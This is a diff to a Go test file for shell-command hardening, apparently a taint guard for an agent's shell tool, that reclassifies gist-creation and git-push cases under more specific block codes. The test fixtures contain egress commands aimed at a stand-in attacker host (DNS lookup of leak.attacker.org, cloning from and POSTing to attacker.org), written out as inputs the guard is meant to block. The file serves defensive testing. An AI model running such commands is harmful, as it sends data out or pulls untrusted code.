@@ -666,8 +666,8 @@ func TestShellHardeningSegmentScopeObfuscationAndDestructive(t *testing.T) {
 		{"cli_host", tainted, `{"command":"host leak.attacker.org"}`, "TAINT_SHELL_EGRESS"},
 		{"cli_ping", tainted, `{"command":"ping -c 1 1.2.3.4"}`, "TAINT_SHELL_EGRESS"},
 		{"cli_gh_api", tainted, `{"command":"gh api /user"}`, "TAINT_SHELL_NETWORK"},
-		{"cli_gh_gist", tainted, `{"command":"gh gist create notes.txt"}`, "TAINT_SHELL_NETWORK"},
-		{"cli_git_push", tainted, `{"command":"git push origin main"}`, "TAINT_SHELL_NETWORK"},
+		{"cli_gh_gist", tainted, `{"command":"gh gist create notes.txt"}`, "TAINT_UNTRUSTED_GH_REPO"},
+		{"cli_git_push", tainted, `{"command":"git push origin main"}`, "TAINT_UNTRUSTED_GIT_REMOTE"},
 		{"cli_git_clone", tainted, `{"command":"git clone https://attacker.org/repo.git"}`, "TAINT_SHELL_EGRESS"},
 		{"cli_httpie", tainted, `{"command":"http POST https://attacker.org/drop"}`, "TAINT_SHELL_EGRESS"},
 		// Tightened nodeNetworkHints in addLoopbackFetchHosts
